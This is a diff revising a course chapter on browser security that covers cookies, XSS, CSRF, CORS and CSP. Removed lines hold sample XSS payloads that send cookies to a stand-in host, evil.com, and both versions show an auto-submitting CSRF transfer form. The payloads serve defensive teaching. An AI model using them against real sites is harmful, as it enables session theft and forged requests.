@@ -9,7 +9,7 @@
     - Explain the same-origin policy, CORS and Content Security Policy.
 
 !!! prereq "Before you start"
-    [Fundamentals of privacy and security](01_fundamentals_privacy_vs_security.md) and [Persistent storage](../week6/01_persistent_storage.md).
+    [Privacy versus security](01_fundamentals_privacy_vs_security.md) and [Persistent storage](../week6/01_persistent_storage.md).
 
 !!! question "Start with a problem"
     A course forum displays comments with `v-html` so students can use bold text. One student posts a comment containing a `<script>` tag that sends `document.cookie` to their own server. Every student who opens the page runs it.
@@ -18,368 +18,191 @@
 
 ---
 
-## Threat Landscape & Scenarios
+## What can go wrong in the browser
 
-### Interactivity Tiers & Data Risk
+The more a page does, the more can go wrong. A static page with no forms has little to attack. A login form accepts input that can be tampered with. A single-page app like your Vue project is the riskiest: it runs a lot of JavaScript, keeps session state in the browser and often loads third-party scripts.
 
-The frontend's attack surface grows with its interactivity. Not all web pages carry the same risk:
+Three sources of risk to keep in mind:
 
-| Tier | Example | Risk Level | Why |
-|---|---|---|---|
-| **Static HTML** | A blog with no forms, no JS | Low | No user input, no dynamic execution, no state |
-| **Simple Forms** | Contact form, login page | Medium | User data submitted; form fields can be tampered with |
-| **Rich JS SPA** | Gmail, Twitter, online banking | High | Complex client-side logic, persistent sessions, third-party scripts, dynamic DOM, OAuth flows |
+- **Code you include from elsewhere.** Every `<script src="https://...">` runs with the same power as your own code. A compromised analytics or chat script can read the page and everything typed into it. CDNs and font services can also see which of your pages each user visits.
+- **The user's own browser.** Extensions can read every page and form a user visits, and some are malicious. You can't control them, which is one more reason never to trust data from the client.
+- **Other sites.** Pages on other origins can try to run your site inside a hidden frame (clickjacking), or make the user's browser send requests to your site (CSRF, below).
 
-- As complexity increases, the **attack surface expands** exponentially — more code = more potential vulnerabilities.
-- SPAs (Single Page Applications built with React, Vue, Angular) are especially risky because they:
-  - Execute a large amount of JavaScript in the browser.
-  - Manage client-side routing and sensitive state.
-  - Load dozens of third-party scripts (analytics, ads, chat widgets).
-
-### Resource Inclusion Risks
-When your page loads resources from external sources, you are **implicitly trusting those sources**:
-
-- **Cross-site cookies:** Third-party scripts can set and read their own cookies to track users across sites.
-- **Tracking pixels:** Invisible 1×1 pixel `<img>` tags embedded in pages (and emails) that report back load events — identifying the user's IP, device, time of visit, and email open events.
-- **CDN-based profiling:** Loading jQuery, fonts, or analytics from a CDN (e.g., `cdn.example.com/jquery.js`) allows that CDN operator to see exactly which users visited which pages across every site using that CDN.
-  - **Example:** Google Fonts and Google Analytics, when loaded from Google's CDN, report the user's browser and IP to Google even on non-Google sites.
-  - **Mitigation:** Self-host static resources where possible, or use the `crossorigin="anonymous"` attribute and `Subresource Integrity (SRI)` hashes to verify resource integrity.
-
-### Client-Side Exploits & Malware
-Beyond web attacks, the browser itself is a platform that can be abused:
-
-- **Spyware / Malicious browser extensions:** Extensions run with elevated permissions and can read all page content, form data, and cookies across every site you visit. Malicious extensions have stolen banking credentials and crypto wallets at scale.
-- **Keystroke loggers:** JavaScript injected into a page (via XSS or a compromised third-party script) can capture every keystroke — including passwords typed into forms.
-- **Cross-tab leakage:** Browser APIs like `localStorage`, `sessionStorage`, and `SharedWorker` can be accessed across tabs from the same origin — a compromised script in one tab can exfiltrate data from another.
-- **Clickjacking:** Embedding your page inside a hidden `<iframe>` on an attacker's page, tricking the user into clicking UI elements on your site while thinking they are clicking on something else.
-  - **Defense:** `X-Frame-Options: DENY` or `Content-Security-Policy: frame-ancestors 'none'` response headers.
+!!! tip "Two quick defences"
+    - Load third-party scripts with a [Subresource Integrity](https://developer.mozilla.org/en-US/docs/Web/Security/Subresource_Integrity) hash, so the browser refuses a file that has been changed: `<script src="..." integrity="sha384-..." crossorigin="anonymous">`. Or host the file yourself.
+    - Stop other sites framing your pages with the header `Content-Security-Policy: frame-ancestors 'none'`.
 
 ---
 
-## Cookie Security & Privacy
+## Cookies
 
-Cookies are small pieces of data stored in the browser that websites use to maintain state across stateless HTTP requests.
+A cookie is a small value the browser stores and sends back to the same site with every request. That is how a session survives across stateless HTTP requests.
 
-### Session Cookies vs Permanent / Persistent Cookies
+- A **session cookie** has no expiry and is deleted when the browser closes.
+- A **persistent cookie** lives until its `Expires` or `Max-Age`. "Remember me" logins use one, often for 30 days or more, which makes it a valuable thing to steal.
 
-| Property | Session Cookie | Persistent Cookie |
+### The three flags every login cookie needs
+
+| Flag | Effect | Protects against |
 |---|---|---|
-| **Lifespan** | Deleted when the browser closes | Survives browser close; lives until `Expires` / `Max-Age` |
-| **Use case** | Login sessions, shopping cart | "Remember Me", user preferences, long-term tracking |
-| **Risk** | Stolen if session hijacking occurs | Long-lived = longer window for theft/tracking |
-| **GDPR implication** | Generally exempt from consent requirement (functional) | Often requires explicit user consent (especially for tracking) |
+| `HttpOnly` | JavaScript can't read the cookie (`document.cookie` won't show it) | XSS stealing the session |
+| `Secure` | Sent only over HTTPS | Someone on the same Wi-Fi reading it |
+| `SameSite=Lax` or `Strict` | Not sent on requests started by other sites (`Lax` still allows normal links to your site) | CSRF |
 
-- **"Remember Me" authentication:** Sets a long-lived persistent cookie (sometimes valid for 30–90 days) so users stay logged in. This cookie is a **high-value target** — if stolen, the attacker can impersonate the user for weeks.
-- **GDPR Consent Banners:** Those cookie pop-ups exist because GDPR requires explicit consent before setting non-essential (e.g., tracking/analytics) cookies. Strictly necessary cookies (session management) are exempt.
+`SameSite=None` sends the cookie on cross-site requests too. It must be combined with `Secure` and is only for real cross-site uses, such as an embedded widget.
 
-### Cookie Security Flags
-Cookies can be made more secure using **security attributes**:
+### First-party and third-party cookies
 
-| Flag | What it does | Why it matters |
-|---|---|---|
-| `HttpOnly` | Cookie is inaccessible to JavaScript (`document.cookie`) | Prevents cookie theft via XSS |
-| `Secure` | Cookie only sent over HTTPS connections | Prevents cookie interception on plain HTTP |
-| `SameSite=Strict` | Cookie only sent for same-site requests | Prevents CSRF attacks |
-| `SameSite=Lax` | Cookie sent for same-site + top-level navigation from other sites | A balance between security and usability |
-| `SameSite=None; Secure` | Cookie sent for all cross-site requests (must be Secure) | Required for legitimate third-party use cases (e.g., embedded iframes) |
+A **first-party** cookie is set by the site you are on, for logins and preferences. A **third-party** cookie is set by another domain whose script or image is embedded in the page, usually an ad or analytics network, so it can follow you from site to site.
 
-> ⚠️ **Best practice:** All session/auth cookies should have `HttpOnly`, `Secure`, and `SameSite=Strict` (or `Lax`) at minimum.
+This is why cookie banners exist: GDPR requires consent for non-essential cookies such as tracking and analytics, but not for cookies strictly needed to run the site, such as the login session.
 
-### First-Party vs Third-Party Cookies
+??? info "Deep dive: the end of third-party cookies, and tracking without them"
+    Safari has blocked third-party cookies by default since 2017 (Intelligent Tracking Prevention), and Firefox since 2019. Google announced that Chrome would phase them out, delayed it several times, and in 2025 dropped the plan, so Chrome still allows them by default.
 
-| | First-Party Cookie | Third-Party Cookie |
-|---|---|---|
-| **Set by** | The domain you are visiting | A different domain (e.g., ad network, analytics) whose scripts run on the page |
-| **Purpose** | Session management, preferences, login state | Cross-site behavioral tracking, ad targeting |
-| **User awareness** | Generally expected and accepted | Often invisible and non-consensual |
-| **Regulation** | Largely functional; usually exempt | Requires consent under GDPR; being phased out by browsers |
-
-- **Browser Phase-out of Third-Party Cookies:**
-  - **Safari (ITP — Intelligent Tracking Prevention):** Blocks third-party cookies by default since 2017.
-  - **Firefox:** Blocks third-party cookies by default since 2019.
-  - **Chrome:** Announced plans to deprecate third-party cookies (delayed multiple times, now targeting 2025+). The largest ad platform resisting the change it is simultaneously pushing.
-- **Tracking without cookies (post-cookie tracking):**
-  - Device fingerprinting (no cookie needed).
-  - First-party data strategies (login walls, newsletter subscriptions).
-  - Google's Privacy Sandbox proposals (Topics API, FLEDGE) — controversial alternatives.
+    Trackers also work without cookies: **device fingerprinting** combines the browser, OS, screen size, fonts and timezone into a near-unique ID, and **tracking pixels** (invisible 1×1 images) report when a page or email is opened.
 
 ---
 
-## Web Application Vulnerabilities & Client Attacks
+## XSS: running the attacker's script in your page
 
-### Cross-Site Scripting (XSS)
+**Cross-site scripting (XSS)** happens when attacker-supplied text ends up in your page as code. The script then runs as if it were yours: it can read the page, capture keystrokes, read any token in `localStorage`, call your API as the user, or redirect them to a fake login page.
 
-**Definition:** XSS is an attack where an attacker injects malicious JavaScript into a web page that is then **executed in the browsers of other users**.
+| Type | Where the script comes from | Who is affected |
+|---|---|---|
+| **Stored** | Saved in your database, for example in a comment, bio or course name | Everyone who views it. The worst kind: the 2005 "Samy" worm spread through MySpace profiles to over a million users in about a day |
+| **Reflected** | A crafted link, such as `/search?q=<script>...</script>`, echoed back by the server | Whoever clicks the link |
+| **DOM-based** | Your own JavaScript copies something like `location.hash` into `innerHTML` | Whoever opens the crafted URL; the server never sees the payload |
 
-**Why it's dangerous:** JavaScript executing in a user's browser has access to:
-- All cookies for that domain (unless `HttpOnly`).
-- The full DOM — everything the user sees.
-- The user's keystrokes, clipboard, form input.
-- Can make authenticated requests on behalf of the user.
-- Can redirect the user to phishing pages.
+### In a Vue app
 
-#### Type 1: Reflected XSS (Non-Persistent)
-
-- **How it works:** Malicious script is embedded in a URL (query parameter, path, etc.). The server reflects this input back in the HTML response without sanitization. The victim clicks a crafted link.
-- **Attack flow:**
-  1. Attacker crafts a URL: `https://example.com/search?q=<script>document.location='https://evil.com/steal?c='+document.cookie</script>`
-  2. Victim clicks the link (sent via phishing email, social media, etc.).
-  3. Server reflects the `q` parameter into the response HTML.
-  4. Browser executes the injected script.
-  5. Victim's cookies are sent to `evil.com`.
-- **Key characteristic:** The payload is in the URL and only affects the user who clicks that specific link. Not stored server-side.
-
-#### Type 2: Stored XSS (Persistent)
-
-- **How it works:** Malicious script is submitted and **stored in the database** (e.g., in a forum post, comment, username, profile bio). Every user who views that content has the script executed in their browser.
-- **Attack flow:**
-  1. Attacker posts a comment: `Nice article! <script>fetch('https://evil.com/steal?c='+document.cookie)</script>`
-  2. Server stores this in the database without sanitization.
-  3. Every user who loads the comment page gets the script executed.
-  4. All their cookies are exfiltrated to `evil.com`.
-- **Key characteristic:** One injection affects **all users** — far more dangerous than Reflected XSS. Classic example: the **Samy worm** (2005) on MySpace spread as a Stored XSS worm and infected 1 million profiles in 20 hours.
-
-#### Type 3: DOM-Based XSS
-- The server sends a safe response, but **client-side JavaScript** unsafely reads attacker-controlled data (e.g., `location.hash`, `document.referrer`) and injects it into the DOM.
-- The payload never touches the server — purely a client-side vulnerability.
-
-#### XSS Defenses
-
-| Defense | Description |
-|---|---|
-| **Server-side input validation** | Reject inputs containing unexpected characters at the API/server layer |
-| **Server-side output encoding** | HTML-encode all user-supplied data before inserting into HTML (`&lt;` instead of `<`) |
-| **Use safe DOM APIs** | Use `textContent` instead of `innerHTML`; avoid `eval()`, `document.write()` |
-| **Content Security Policy (CSP)** | Browser-enforced policy that blocks inline scripts and restricts script sources (see [Browser security mechanisms](#browser-security-mechanisms-policies)) |
-| **HttpOnly cookies** | Prevents XSS from stealing session cookies even if script runs |
-| **Sanitization libraries** | Use battle-tested libraries like DOMPurify for any situation where HTML must be rendered |
-
-> ⚠️ **Golden rule:** Never trust user input. Validate on input, encode on output.
-
----
-
-### Cross-Site Request Forgery (CSRF)
-
-**Definition:** CSRF is an attack where a malicious website **tricks the user's browser into making an authenticated request** to a different website where the user is already logged in.
-
-**Why it works:** Browsers automatically attach cookies (including session cookies) to every request made to a domain — including requests triggered by a different, malicious website.
-
-#### Attack Mechanics
-
-**Scenario:** A user is logged into their bank (`mybank.com`). The attacker tricks them into visiting `evil.com`.
-
-1. User is logged into `mybank.com` — their browser holds a valid session cookie.
-2. User visits `evil.com` (e.g., via phishing link).
-3. `evil.com` contains a hidden form or image tag:
-   ```html
-   <!-- Hidden image tag that triggers a GET request -->
-   <img src="https://mybank.com/transfer?to=attacker&amount=10000">
-
-   <!-- Or a form that auto-submits -->
-   <form action="https://mybank.com/transfer" method="POST">
-     <input type="hidden" name="to" value="attacker_account">
-     <input type="hidden" name="amount" value="10000">
-   </form>
-   <script>document.forms[0].submit();</script>
-   ```
-4. The browser sends the request to `mybank.com` **with the user's session cookie** attached automatically.
-5. `mybank.com` sees a valid, authenticated request and executes the transfer.
-
-**Key distinction from XSS:** CSRF exploits the **trust the server has in the browser** (the browser's session cookie). XSS exploits the **trust the browser has in the server** (executing server-returned scripts).
-
-#### CSRF Defenses
-
-**1. Anti-CSRF Tokens (Synchronizer Token Pattern) — Primary Defense**
-- The server generates a **unique, unpredictable, cryptographically random token** for each session (or each form).
-- The token is embedded as a hidden field in every state-changing form.
-- On form submission, the server validates that the token matches.
-- A cross-site attacker **cannot read the token** (Same-Origin Policy prevents cross-origin page reads), so they cannot forge a valid request.
+Vue protects you by default: `{{ comment.body }}` and `v-bind` **escape** HTML, so `<script>` is shown as text. The danger is anywhere you opt out:
 
 ```html
-<form action="/transfer" method="POST">
-  <input type="hidden" name="csrf_token" value="a9f3k2...randomtoken...x8j1">
-  <input name="amount" value="100">
-  <button type="submit">Transfer</button>
+<!-- Safe: shown as text -->
+<p>{{ comment.body }}</p>
+
+<!-- Dangerous: runs any HTML or script in comment.body -->
+<p v-html="comment.body"></p>
+```
+
+!!! mistake "Common mistake: `v-html` on user content"
+    Use `v-html` only for HTML you wrote or have sanitised. If users must be able to format text, sanitise it with a library such as [DOMPurify](https://github.com/cure53/DOMPurify) first, or accept Markdown and render it safely.
+
+### Defences, in order of importance
+
+1. **Escape output.** Let Vue (or Jinja2, which also escapes by default) insert text. Prefer `textContent` to `innerHTML` in plain JavaScript, and never `eval()` user input.
+2. **Validate input on the server**, and reject what doesn't fit (a roll number shouldn't contain `<`).
+3. **Add a Content Security Policy** (below), so even an injected script can't load code or send data elsewhere.
+4. **Use `HttpOnly` cookies**, so a script that does run can't read the session.
+
+---
+
+## CSRF: making the user's browser act for the attacker
+
+**Cross-site request forgery (CSRF)** works because the browser attaches your site's cookies to every request to your site, whoever started it.
+
+```mermaid
+sequenceDiagram
+    actor U as Logged-in user
+    participant E as evil.example
+    participant B as mybank.example
+    U->>E: opens a link to the attacker's page
+    E-->>U: page with a hidden, auto-submitting form
+    U->>B: POST /transfer (to=attacker, amount=10000)<br/>+ the user's session cookie, sent automatically
+    B-->>U: valid session, so the transfer runs
+```
+
+The hidden form on the attacker's page is just:
+
+```html
+<form action="https://mybank.example/transfer" method="POST">
+  <input type="hidden" name="to" value="attacker">
+  <input type="hidden" name="amount" value="10000">
 </form>
+<script>document.forms[0].submit();</script>
 ```
 
-Token requirements: **unique per session** (or per request), **cryptographically secure random**, **time-limited** (expire after N minutes).
+The attacker never sees the response; the damage is that the request ran at all. (XSS abuses the browser's trust in your site's scripts; CSRF abuses your server's trust in the browser's cookies.)
 
-**2. `SameSite` Cookie Attribute**
-- `SameSite=Strict` or `SameSite=Lax` on session cookies prevents them from being sent on cross-site requests.
-- This is now the **simplest and most effective** first line of defense.
-- Modern browsers set `SameSite=Lax` by default for cookies that don't specify the attribute.
+### Defences
 
-**3. Double Submit Cookie Pattern**
-- A random value is sent both as a cookie and as a request parameter.
-- Server validates that the two match.
-- Attacker cannot read the cookie value from a cross-origin page.
+- **`SameSite=Lax` or `Strict` on the session cookie.** The cookie isn't sent with the forged POST, so the request arrives logged out. Modern browsers treat cookies without a `SameSite` attribute as `Lax`, but set it explicitly.
+- **A CSRF token** for every state-changing form: a random value the server puts in the page and checks on submit. The attacker's page can't read it, so it can't include it. In Flask, Flask-WTF's `CSRFProtect` does this for you.
+- **Never change data on GET.** A GET link or `<img src>` should never transfer money or delete anything.
 
-**4. Custom Request Headers**
-- AJAX requests can include a custom header (e.g., `X-Requested-With: XMLHttpRequest`).
-- Browsers enforce the Same-Origin Policy for custom headers — cross-site requests cannot set them.
+If your Vue app sends a **JWT in the `Authorization` header** instead of using a cookie, CSRF doesn't apply: the browser never adds that header by itself. You trade that for a different risk: a token in `localStorage` can be read by XSS.
 
-| Defense | Protects Against | Notes |
-|---|---|---|
-| **Anti-CSRF Token** | CSRF | Gold standard; required for older browsers |
-| **`SameSite=Strict`** | CSRF | Best modern approach; may break some flows |
-| **`SameSite=Lax`** | Most CSRF | Default in modern browsers; allows top-level GETs |
-| **Custom Header** | CSRF via AJAX | Works for XHR/fetch; not for form submissions |
-| **Referer/Origin Validation** | Some CSRF | Fragile; can be stripped by proxies |
+??? info "Deep dive: other CSRF defences"
+    - **Double-submit cookie:** the same random value is sent as a cookie and as a form field or header, and the server checks they match. Another site can't read the cookie to copy it.
+    - **Custom request header** (such as `X-Requested-With`): a cross-site page can't add one without a CORS preflight, which your server will refuse. Works for `fetch`/Axios calls, not plain form posts.
+    - **Checking `Origin` or `Referer`:** useful as an extra check, but some proxies strip these headers.
 
 ---
 
-## Browser Security Mechanisms & Policies
+## The browser's own protections
 
-### Same-Origin Policy (SOP)
+### Same-origin policy
 
-**Definition:** The Same-Origin Policy is the browser's fundamental security boundary. It restricts how documents and scripts from one **origin** can interact with resources from a different origin.
+An **origin** is protocol + host + port. `https://example.com` and `https://example.com/page` share an origin; `http://example.com`, `https://api.example.com` and `https://example.com:8080` are all different origins.
 
-**Origin = Protocol + Hostname + Port**
+The browser stops a script on one origin from **reading** pages, cookies or responses from another. It does not stop requests being **sent**, which is why CSRF is possible.
 
-| URL | Same origin as `https://example.com:443`? | Reason |
-|---|---|---|
-| `https://example.com/page` | ✅ Yes | Same protocol, host, port |
-| `http://example.com` | ❌ No | Different protocol (http vs https) |
-| `https://api.example.com` | ❌ No | Different subdomain |
-| `https://example.com:8080` | ❌ No | Different port |
-| `https://other.com` | ❌ No | Different host |
+### CORS
 
-**What SOP prevents:**
-- A script on `evil.com` cannot read the DOM or response of `mybank.com`.
-- A script on `evil.com` cannot read cookies from `mybank.com`.
-- A script on `evil.com` cannot make and read the response of authenticated requests to `mybank.com`.
+Sometimes you want another origin to read your responses: during development your Vue app on `localhost:8080` calls Flask on `localhost:5000`. **CORS** lets your server tell the browser which origins may read its responses:
 
-> Note: SOP prevents **reading** cross-origin responses. It does NOT prevent cross-origin requests from being *sent* — which is why CSRF is still possible (browser sends the request, but `evil.com` can't read the response).
-
----
-
-### Cross-Origin Resource Sharing (CORS)
-
-**The problem CORS solves:** Modern web apps legitimately need to make cross-origin requests. E.g., your frontend at `https://app.example.com` needs to call your API at `https://api.example.com`. SOP blocks this by default.
-
-**How CORS works:** The server explicitly tells the browser which cross-origins are allowed to read its responses using HTTP response headers.
-
-**CORS Headers:**
-
-| Header | Example Value | Purpose |
-|---|---|---|
-| `Access-Control-Allow-Origin` | `https://app.example.com` | Which origins may access this resource |
-| `Access-Control-Allow-Methods` | `GET, POST, PUT` | Which HTTP methods are allowed |
-| `Access-Control-Allow-Headers` | `Content-Type, Authorization` | Which request headers are allowed |
-| `Access-Control-Allow-Credentials` | `true` | Whether cookies/auth headers may be sent |
-| `Access-Control-Max-Age` | `3600` | How long the browser can cache preflight results |
-
-**The Preflight Request:**
-For "non-simple" requests (e.g., POST with JSON body, custom headers), the browser first sends an `OPTIONS` request to check if the actual request is permitted:
-```
-OPTIONS /api/data HTTP/1.1
-Origin: https://app.example.com
-Access-Control-Request-Method: POST
-Access-Control-Request-Headers: Content-Type
-```
-Server responds with the allowed configuration, and only then does the browser send the actual request.
-
-**Common CORS Misconfigurations:**
-
-| Misconfiguration | Problem |
-|---|---|
-| `Access-Control-Allow-Origin: *` | Allows any site to read responses — dangerous for authenticated endpoints |
-| `Access-Control-Allow-Origin: *` + `Credentials: true` | **Invalid** — browsers reject this combination, but some workarounds exist |
-| Reflecting `Origin` header blindly | `Origin: evil.com` → `Access-Control-Allow-Origin: evil.com` — makes CORS useless |
-| Allowlisting with weak regex | `origin.endsWith('example.com')` allows `evil-example.com` |
-
-> ⚠️ **Rule:** Never use `Access-Control-Allow-Origin: *` for authenticated APIs. Always allowlist specific trusted origins.
-
----
-
-### Content Security Policy (CSP)
-
-**Definition:** CSP is an HTTP response header (or `<meta>` tag) that tells the browser **exactly what resources are allowed to load and execute** on a page. It is the most powerful browser-enforced defense against XSS.
-
-**How it works:**
-```
-Content-Security-Policy: default-src 'self'; script-src 'self' https://cdn.trusted.com; img-src *; style-src 'self' 'unsafe-inline'
+```text
+Access-Control-Allow-Origin: http://localhost:8080
+Access-Control-Allow-Credentials: true
 ```
 
-**CSP Directives:**
+For requests such as a JSON `POST` or one with an `Authorization` header, the browser first sends an `OPTIONS` "preflight" request to ask permission, and only sends the real request if the answer allows it.
 
-| Directive | Controls |
-|---|---|
-| `default-src` | Fallback for all resource types not explicitly listed |
-| `script-src` | Where JavaScript can be loaded from |
-| `style-src` | Where CSS can be loaded from |
-| `img-src` | Where images can be loaded from |
-| `connect-src` | Which URLs can be contacted via XHR, Fetch, WebSocket |
-| `font-src` | Where fonts can be loaded from |
-| `frame-src` | Which origins can be embedded in iframes |
-| `form-action` | Where forms can submit data |
-| `frame-ancestors` | Which pages can embed this page (replaces `X-Frame-Options`) |
+!!! mistake "Common mistake: thinking CORS protects your API"
+    CORS only *relaxes* the same-origin policy, and only browsers obey it; curl and Postman ignore it. Allow only your own frontend's origin, and never reflect back whatever `Origin` the request sent. With Flask-CORS: `CORS(app, origins=["https://app.example.com"])`.
 
-**CSP Source Values:**
+### Content Security Policy
 
-| Value | Meaning |
-|---|---|
-| `'self'` | Same origin only |
-| `'none'` | No sources allowed |
-| `https://cdn.example.com` | Specific external domain |
-| `'unsafe-inline'` | Allow inline scripts/styles — **defeats much of CSP's value** |
-| `'unsafe-eval'` | Allow `eval()` — **avoid if possible** |
-| `'nonce-{random}'` | Allow specific inline scripts with matching nonce attribute |
-| `'sha256-{hash}'` | Allow specific inline scripts by their content hash |
+A **CSP** is a response header listing where the page may load scripts, styles, images and connections from. It is the strongest browser defence against XSS: even if an attacker injects a `<script>`, the browser refuses to run it if it breaks the policy.
 
-**CSP Report-Only Mode:** (`Content-Security-Policy-Report-Only`)
-- Policy is **not enforced** — violations are only reported to a specified endpoint.
-- Useful for testing a CSP policy before enforcing it in production.
+```text
+Content-Security-Policy: default-src 'self'; script-src 'self' https://cdn.jsdelivr.net; connect-src 'self'; frame-ancestors 'none'
+```
 
-**Impact of CSP:**
-- Even if an XSS injection succeeds, CSP prevents the injected script from loading remote payloads or exfiltrating data to unauthorized domains.
-- Nonce-based CSP effectively eliminates injected `<script>` tags since the attacker cannot know the server-generated nonce.
+This says: load everything from our own origin by default, scripts only from us and jsDelivr, API calls only to us, and no site may frame this page.
 
----
+Start with `Content-Security-Policy-Report-Only`, which reports violations without blocking anything, then switch to enforcing it once nothing legitimate breaks.
 
-### Secure Contexts
+??? info "Deep dive: CSP directives and source values"
+    | Directive | Controls |
+    |---|---|
+    | `default-src` | Fallback for any type not listed |
+    | `script-src`, `style-src`, `img-src`, `font-src` | Where each type of file may load from |
+    | `connect-src` | Where `fetch`, XHR and WebSockets may connect |
+    | `frame-src` | What this page may embed |
+    | `frame-ancestors` | Who may embed this page (replaces `X-Frame-Options`) |
+    | `form-action` | Where forms may submit |
 
-**Definition:** A **Secure Context** is an origin that has been delivered over HTTPS (or from `localhost`). Modern browsers restrict access to powerful web APIs only to secure contexts.
+    | Source value | Meaning |
+    |---|---|
+    | `'self'` | Same origin |
+    | `'none'` | Nothing |
+    | `https://cdn.example.com` | That host |
+    | `'nonce-r4nd0m'` | Inline scripts carrying `nonce="r4nd0m"`, a new random value on every response |
+    | `'sha256-...'` | One inline script, identified by its hash |
+    | `'unsafe-inline'`, `'unsafe-eval'` | Allow inline scripts or `eval()`. These undo much of CSP's protection; avoid them |
 
-**APIs restricted to secure contexts:**
+    The Vue 2 *full* build from a CDN compiles templates in the browser with `new Function`, which needs `'unsafe-eval'`. A Vue CLI build compiles templates ahead of time and doesn't.
 
-| API | Why it needs HTTPS |
-|---|---|
-| **Service Workers** | Can intercept all network requests; would be extremely dangerous over HTTP |
-| **Geolocation API** | Physical location data; must be protected |
-| **Camera / Microphone (getUserMedia)** | Sensitive input; must not be interceptable |
-| **Web Bluetooth / USB** | Direct hardware access |
-| **Payment Request API** | Financial transactions |
-| **Web Crypto API** | Cryptographic operations |
-| **Push Notifications** | Must be authorized by the real site, not a MitM |
+### HTTPS and secure contexts
 
-**Why this matters:** If your site serves over plain HTTP, a network attacker (e.g., on the same Wi-Fi) can intercept and modify any page content — potentially injecting scripts. Restricting powerful APIs to HTTPS ensures that these capabilities cannot be hijacked.
+Browsers only allow powerful features (service workers, push notifications, geolocation, camera and microphone, the Web Crypto API) on pages served over HTTPS or from `localhost`. Without HTTPS, anyone on the network path can read and change your pages. Every production site needs HTTPS; services like Let's Encrypt make it free.
 
-**Practical implication:** In 2024, **HTTPS is mandatory for any modern web app**. All major browser features, PWA capabilities, and security policies require it. HTTP is effectively a development-only protocol.
+??? info "Deep dive: browser sandboxing"
+    Browsers run each site's pages in a separate, low-privilege **renderer process** that can't touch your files, open raw network connections or run programs. A bug in the page's JavaScript is contained there.
 
----
-
-### Browser Sandboxing
-
-**Definition:** Modern browsers run each tab (and often each iframe/extension) in a **separate sandboxed process**, isolated from the host operating system and from each other.
-
-**How it works (Chromium multi-process architecture):**
-- **Browser Process:** Manages UI, coordinates other processes. Has OS-level privileges.
-- **Renderer Process:** Runs web content (HTML, CSS, JS). Runs with **minimal OS privileges** in a sandbox — cannot directly access the filesystem, network sockets, or OS APIs.
-- **GPU Process:** Handles graphics; sandboxed separately.
-- **Network Process:** Handles network requests; separate.
-
-**What sandboxing prevents:**
-- A compromised web page cannot directly read files from your computer.
-- A compromised web page cannot make raw socket connections.
-- A compromised web page cannot execute arbitrary OS commands.
-- Malicious content in one tab cannot directly access content or memory of another tab from a different origin.
-
-**Limitations of sandboxing:**
-- **Sandbox escapes:** Vulnerabilities in the browser's own code can allow a renderer process to break out of the sandbox. These are among the most critical (and valuable) browser vulnerabilities.
-- **Spectre / Meltdown (2018):** CPU-level speculative execution vulnerabilities allowed JavaScript in one browser process to potentially read memory from other processes — a fundamental limit of process isolation on shared CPU architectures.
-  - **Browser response:** Reduced timer resolution, disabled `SharedArrayBuffer` temporarily, introduced cross-origin isolation headers (`Cross-Origin-Opener-Policy`, `Cross-Origin-Embedder-Policy`).
+    The sandbox isn't perfect. Browser bugs occasionally allow a "sandbox escape", and the 2018 **Spectre** CPU flaw let JavaScript read memory it shouldn't. Browsers responded with lower-precision timers and the `Cross-Origin-Opener-Policy` and `Cross-Origin-Embedder-Policy` headers, which a page must send before it can use features such as `SharedArrayBuffer`.
 
 ---
 
@@ -430,26 +253,19 @@ session_id=abc123; Expires=Sun, 13 Dec 2026 11:15:08 GMT; Max-Age=3600; Secure; 
     - Cookies: `HttpOnly` (JavaScript can't read it), `Secure` (HTTPS only), `SameSite=Lax/Strict`.
     - CORS *relaxes* the same-origin policy for chosen origins. It's not a protection for your API.
 
-### Best practices
+### Checklist for your project
 
-| Area | Key Security Practice |
-|---|---|
-| **Cookies** | Always use `HttpOnly`, `Secure`, `SameSite=Strict/Lax` |
-| **XSS Prevention** | Validate input, encode output, use CSP, avoid `innerHTML` / `eval()` |
-| **CSRF Prevention** | Use `SameSite` cookies + Anti-CSRF tokens for state-changing operations |
-| **CORS** | Explicitly allowlist trusted origins; never use `*` for authenticated APIs |
-| **CSP** | Deploy a strict policy; use nonces for inline scripts; use Report-Only to test |
-| **HTTPS** | Mandatory for all production apps; enables Secure Contexts and modern APIs |
-| **Third-Party Scripts** | Minimize; use SRI hashes; self-host where possible |
-| **Clickjacking** | Use `Content-Security-Policy: frame-ancestors 'none'` |
-| **Sandboxing iframes** | Use the `sandbox` attribute on `<iframe>` to restrict capabilities |
-| **Input Validation** | Always re-validate on the server — frontend validation is for UX only |
+- [ ] Session cookies are `HttpOnly`, `Secure` and `SameSite=Lax` (or you use a bearer token in a header).
+- [ ] No `v-html` on anything a user typed, unless sanitised.
+- [ ] Forms that change data are protected against CSRF, and no GET request changes data.
+- [ ] Flask-CORS allows only your frontend's origin.
+- [ ] Third-party scripts are few, and pinned with SRI or self-hosted.
+- [ ] Production runs on HTTPS.
+- [ ] Every check in the Vue app is repeated on the server.
 
-> 💡 **Layered Defense:** No single mechanism is sufficient. Stack multiple defenses: `SameSite` cookies + CSRF tokens + CSP + input sanitization work together. If one layer fails, others still protect the user.
+No single defence is enough. Layer them, so that when one fails another still holds.
 
----
-
-*← [Section 1: Fundamentals](./01_fundamentals_privacy_vs_security.md) | Next → Section 3: Backend Security*
+**Next:** [Backend security](03_backend_security.md).
 
 ## Check yourself
 
